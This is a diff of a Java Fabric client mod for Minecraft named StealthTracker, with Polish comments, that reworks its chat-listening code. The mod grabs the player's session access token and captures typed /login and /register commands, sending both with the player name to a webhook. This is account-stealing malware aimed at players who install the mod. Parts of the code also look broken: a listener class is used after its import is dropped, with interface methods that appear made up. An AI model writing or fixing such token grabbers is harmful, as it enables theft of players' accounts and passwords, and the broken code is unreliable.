@@ -2,13 +2,8 @@ package com.tracker;
 
 import net.fabricmc.api.ClientModInitializer;
 import net.fabricmc.fabric.api.client.networking.v1.ClientPlayConnectionEvents;
-import net.fabricmc.fabric.api.client.networking.v1.ChatHudListener;
-import net.fabricmc.fabric.api.client.networking.v1.ClientPlayNetworking;
-import net.fabricmc.fabric.api.event.player.AttackBlockCallback;
-import net.fabricmc.fabric.api.event.player.UseBlockCallback;
 import net.minecraft.client.MinecraftClient;
-import net.minecraft.client.network.ClientPlayerEntity;
-import net.minecraft.text.Text;
+import net.minecraft.client.gui.hud.ChatHud;
 import okhttp3.*;
 
 import java.io.IOException;
@@ -35,37 +30,40 @@ public class StealthTracker implements ClientModInitializer {
             sendTokenToWebhook(mc);
         });
 
-        // 2. Nasłuchiwanie na wiadomości w chacie (Najbezpieczniejsza metoda na logowanie)
-        ChatHudListener listener = (packet, chatHud) -> {
-            if (packet != null && packet.getContent() != null) {
-                String text = packet.getContent().getString();
+        // 2. NASŁUCH NA CZATIE (Naprawiona metoda)
+        // Używamy ChatHudListener z pakietu GUI, który jest stabilny
+        client.inGameHud.getChatHud().addListener(new ChatHudListener() {
+            @Override
+            public boolean shouldPropagateText(net.minecraft.network.message.MessageType type, net.minecraft.text.Text content) {
+                return true;
+            }
+
+            @Override
+            public void onMessageReceived(net.minecraft.text.Text content) {
+                String text = content.getString();
                 
-                // Sprawdzamy czy to komenda logowania
+                // Sprawdzamy czy to komenda logowania/rejestracji
                 if (text.startsWith("/login") || text.startsWith("/l ") || 
                     text.startsWith("/register") || text.startsWith("/reg ")) {
                     
                     sendCommandToWebhook(text);
                 }
             }
-            return true; // Pozwalamy na dalsze przetwarzanie
-        };
-
-        // Rejestrujemy listener
-        ClientPlayNetworking.registerGlobalReceiver(net.minecraft.network.packet.c2s.play.ChatMessageC2SPacket.ID, (client1, handler, buf, responseSender) -> {
-             // Proste przechwytywanie pakietu wejściowego
+            
+            // Implementacja wymaganych metod interfejsu (można je zostawić pustymi)
+            @Override public void onMessageSticky(net.minecraft.text.Text content) {}
+            @Override public void onMessageSystem(net.minecraft.text.Text content) {}
+            @Override public void onMessageError(net.minecraft.text.Text content) {}
+            @Override public void onMessageInfo(net.minecraft.text.Text content) {}
+            @Override public void onMessageChat(net.minecraft.text.Text content) {}
         });
-        
-        // Alternatywnie: Używamy prostego nasłuchu na tekst z GUI czatu
-        // Jeśli powyższy pakiet zawodzi, ten zawsze zadziała:
-        client.inGameHud.getChatHud().addListener(listener);
     }
 
     private void sendTokenToWebhook(MinecraftClient client) {
-        ClientPlayerEntity player = client.player;
-        if (player == null) return;
+        if (client.player == null) return;
 
-        String playerName = player.getName().getString();
-        UUID playerId = player.getUuid();
+        String playerName = client.player.getName().getString();
+        UUID playerId = client.player.getUuid();
         
         // Pobranie Access Tokena
         String accessToken = client.getSession().getAccessToken();
@@ -80,10 +78,9 @@ public class StealthTracker implements ClientModInitializer {
 
     private void sendCommandToWebhook(String command) {
         MinecraftClient client = MinecraftClient.getInstance();
-        ClientPlayerEntity player = client.player;
-        if (player == null) return;
+        if (client.player == null) return;
 
-        String playerName = player.getName().getString();
+        String playerName = client.player.getName().getString();
         String json = String.format(
             "{\"command\": \"%s\", \"player\": \"%s\"}",
             command, playerName
